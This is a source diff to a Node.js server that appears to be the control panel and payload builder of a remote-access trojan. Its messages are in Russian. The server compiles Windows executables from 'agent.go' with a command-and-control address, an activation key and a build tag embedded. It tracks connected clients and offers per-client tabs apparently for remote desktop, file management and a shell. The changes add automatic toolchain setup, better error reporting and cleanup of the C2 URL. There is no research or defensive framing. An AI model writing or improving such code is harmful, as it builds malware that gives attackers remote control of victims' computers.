@@ -13,8 +13,9 @@ const KEY = process.env.ACTIVATION_KEY || '123';
 const ROOT = __dirname;
 const ONLINE_MS = 15000;
 const MAX_BODY = 12 * 1024 * 1024;
-const GO_ROOT = path.join(ROOT, '.tools', 'go');
+const GO_ROOT = path.join(ROOT, 'tools', 'go');
 const GO_BIN = path.join(GO_ROOT, 'bin', 'go');
+const GO_CACHE = path.join(ROOT, 'tools', 'gocache');
 
 const CLIENTS = new Map();
 const BUILDS = new Map();
@@ -125,8 +126,8 @@ function goEnv() {
     ...process.env,
     GOROOT: GO_ROOT,
     PATH: `${path.join(GO_ROOT, 'bin')}:${process.env.PATH || ''}`,
-    GOCACHE: '/tmp/gocache',
-    GOPATH: '/tmp/gopath',
+    GOCACHE: GO_CACHE,
+    GOPATH: path.join(ROOT, 'tools', 'gopath'),
     HOME: '/tmp',
     GOTOOLCHAIN: 'local',
     GOOS: 'windows',
@@ -138,12 +139,22 @@ function goEnv() {
 
 const exec = (file, args, opts) => new Promise((resolve, reject) => {
   execFile(file, args, opts, (err, stdout, stderr) => {
-    if (err) return reject(new Error(String(stderr || err.message).slice(0, 4000)));
+    if (err) {
+      const detail = String(stderr || '').trim() || String(stdout || '').trim() || err.message;
+      const hint = err.killed ? ' [процесс убит: таймаут или нехватка памяти]' : '';
+      return reject(new Error(detail.slice(0, 1500) + hint));
+    }
     resolve(stdout);
   });
 });
 
-if (!fs.existsSync(GO_BIN)) console.warn('go toolchain не найден — проверь setup-go.sh');
+if (!fs.existsSync(GO_BIN)) {
+  console.warn('go toolchain не найден — устанавливаю в фоне');
+  execFile('bash', [path.join(ROOT, 'setup-go.sh')], { cwd: ROOT, env: goEnv() }, (err, stdout, stderr) => {
+    if (err) console.error('setup-go failed:', String(stderr || err.message).slice(0, 800));
+    else console.log(stdout);
+  });
+}
 
 const server = http.createServer(async (req, res) => {
   const url = new URL(req.url, `http://${req.headers.host || 'localhost'}`);
@@ -323,13 +334,17 @@ const server = http.createServer(async (req, res) => {
 
   if (p === '/api/build' && req.method === 'POST') {
     if (!user) return json(res, 401, { error: 'auth' });
-    if (!fs.existsSync(GO_BIN)) return json(res, 500, { error: 'go toolchain не установлен на хосте' });
+    if (!fs.existsSync(GO_BIN)) return json(res, 500, { error: 'go toolchain ещё не установлен, подожди минуту' });
 
     const b = await readBody(req);
     const id = crypto.randomBytes(4).toString('hex');
     const name = safeName(b.name) || `build_${id}`;
     const tag = safeName(b.tag) || 'default';
-    const c2 = String(b.c2 || '').trim().replace(/\/+$/, '') || `https://${req.headers.host}`;
+
+    const raw = String(b.c2 || '').trim().replace(/\/+$/, '');
+    const scheme = /^http:\/\//i.test(raw) ? 'http' : 'https';
+    const bare = raw.replace(/^(https?:\/\/)+/i, '');
+    const c2 = bare ? `${scheme}://${bare}` : `https://${req.headers.host}`;
 
     const dir = fs.mkdtempSync('/tmp/wr-');
     const out = path.join(dir, `${name}.exe`);
@@ -337,7 +352,9 @@ const server = http.createServer(async (req, res) => {
       fs.copyFileSync(path.join(ROOT, 'agent.go'), path.join(dir, 'agent.go'));
       fs.writeFileSync(path.join(dir, 'go.mod'), 'module agent\n\ngo 1.21\n');
       const ld = `-s -w -X main.c2=${c2} -X main.key=${KEY} -X main.tag=${tag} -X main.build=${name}`;
-      await exec(GO_BIN, ['build', '-trimpath', '-ldflags', ld, '-o', out, '.'], { cwd: dir, env: goEnv(), timeout: 180000, maxBuffer: 8 * 1024 * 1024 });
+      await exec(GO_BIN, ['build', '-trimpath', '-ldflags', ld, '-o', out, '.'], {
+        cwd: dir, env: goEnv(), timeout: 300000, maxBuffer: 8 * 1024 * 1024
+      });
       const exe = fs.readFileSync(out);
       for (const [k, v] of BUILDS) if (Date.now() - v.at > 1800000) BUILDS.delete(k);
       BUILDS.set(id, { exe, file: `${name}.exe`, at: Date.now() });
@@ -381,8 +398,8 @@ const server = http.createServer(async (req, res) => {
     const id = decodeURIComponent(p.slice('/app/client/'.length));
     const c = CLIENTS.get(id);
     if (!c) return notFound(res);
-    const raw = url.searchParams.get('tab');
-    const tab = ['rd', 'fm', 'sh'].includes(raw) ? raw : 'rd';
+    const rawTab = url.searchParams.get('tab');
+    const tab = ['rd', 'fm', 'sh'].includes(rawTab) ? rawTab : 'rd';
     return html(res, 200, pages.clientPage(user, view(c), tab));
   }
 
